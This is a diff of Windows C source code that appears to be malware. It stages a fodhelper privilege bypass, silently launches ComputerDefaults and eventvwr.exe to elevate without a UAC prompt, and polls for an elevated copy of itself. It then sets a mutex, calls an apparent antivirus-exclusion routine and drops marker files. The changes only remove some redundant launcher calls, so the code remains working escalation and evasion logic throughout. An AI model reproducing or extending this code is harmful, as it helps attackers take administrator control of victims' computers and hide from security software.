@@ -850,7 +850,6 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
           for (int i = 1; i < na; i++) { lstrcatW(args, L" \""); lstrcatW(args, av[i]); lstrcatW(args, L"\""); }
           lstrcatW(args, L" -nodoor");
           _fodhelper_stage(slf, args);
-          ShellExecuteW(0, L"open", L"ms-settings:appsfeatures", 0, 0, SW_SHOWNORMAL);
           { STARTUPINFOW s1; ZeroMemory(&s1, sizeof(s1)); s1.cb = sizeof(s1); PROCESS_INFORMATION p1;
             WCHAR c1[128]; lstrcpyW(c1, L"cmd.exe /c ComputerDefaults");
             if (CreateProcessW(0, c1, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s1, &p1)) { CloseHandle(p1.hThread); CloseHandle(p1.hProcess); } }
@@ -878,13 +877,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
           { STARTUPINFOW sA2; ZeroMemory(&sA2, sizeof(sA2)); sA2.cb = sizeof(sA2); PROCESS_INFORMATION pA2;
             WCHAR cA2[32]; lstrcpyW(cA2, L"dccw.exe");
             if (CreateProcessW(0, cA2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &sA2, &pA2)) { CloseHandle(pA2.hThread); CloseHandle(pA2.hProcess); } }
-          { STARTUPINFOW sB2; ZeroMemory(&sB2, sizeof(sB2)); sB2.cb = sizeof(sB2); PROCESS_INFORMATION pB2;
-            WCHAR cB2[32]; lstrcpyW(cB2, L"slui.exe");
-            if (CreateProcessW(0, cB2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &sB2, &pB2)) { CloseHandle(pB2.hThread); CloseHandle(pB2.hProcess); } }
-          { STARTUPINFOW sC2; ZeroMemory(&sC2, sizeof(sC2)); sC2.cb = sizeof(sC2); PROCESS_INFORMATION pC2;
-            WCHAR cC2[32]; lstrcpyW(cC2, L"changepk.exe");
-            if (CreateProcessW(0, cC2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &sC2, &pC2)) { CloseHandle(pC2.hThread); CloseHandle(pC2.hProcess); } }
- { BOOL el = 0; for (int r = 0; r < 3 && !el; r++) { if (r) { STARTUPINFOW sA; ZeroMemory(&sA, sizeof(sA)); sA.cb = sizeof(sA); PROCESS_INFORMATION pA; WCHAR cA[64]; lstrcpyW(cA, L"cmd.exe /c ComputerDefaults"); if (CreateProcessW(0, cA, 0,0,0, CREATE_NO_WINDOW, 0,0, &sA, &pA)) { CloseHandle(pA.hThread); CloseHandle(pA.hProcess); } ShellExecuteW(0, L"open", L"ms-settings:appsfeatures", 0, 0, SW_SHOWNORMAL); { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[32]; lstrcpyW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } } for (int w = 0; w < 16 && !el; w++) { Sleep(250); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (_prefix_ci(e9.szExeFile, L"e_win", 5) && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } if (el) ExitProcess(0); }
+ { BOOL el = 0; for (int r = 0; r < 3 && !el; r++) { if (r) { STARTUPINFOW sA; ZeroMemory(&sA, sizeof(sA)); sA.cb = sizeof(sA); PROCESS_INFORMATION pA; WCHAR cA[64]; lstrcpyW(cA, L"cmd.exe /c ComputerDefaults"); if (CreateProcessW(0, cA, 0,0,0, CREATE_NO_WINDOW, 0,0, &sA, &pA)) { CloseHandle(pA.hThread); CloseHandle(pA.hProcess); }  { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[32]; lstrcpyW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } } for (int w = 0; w < 16 && !el; w++) { Sleep(250); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (_prefix_ci(e9.szExeFile, L"e_win", 5) && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } if (el) ExitProcess(0); }
       }
       { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) hmx = CreateMutexA(0, 0, VERSION_MUTEX); else ExitProcess(0); } _mk("MX"); SetPriorityClass(GetCurrentProcess(), NORMAL_PRIORITY_CLASS); _def_excl(); _mk("EXCL");
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
